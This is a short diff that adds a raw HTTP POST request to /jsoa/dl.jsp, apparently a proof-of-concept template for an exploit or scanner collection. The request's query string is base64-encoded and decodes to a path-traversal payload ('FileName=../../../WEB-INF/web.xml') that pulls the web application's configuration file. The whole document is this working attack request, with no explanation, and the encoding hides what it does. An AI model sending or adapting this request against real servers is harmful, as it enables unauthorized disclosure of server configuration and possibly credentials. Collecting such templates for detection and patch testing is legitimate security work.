@@ -1,0 +1,6 @@
+POST /jsoa/dl.jsp?JkZpbGVOYW1lPS4uLy4uLy4uL1dFQi1JTkYvd2ViLnhtbCZwYXRoPS9h HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.41 Safari/537.36
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+Connection: close
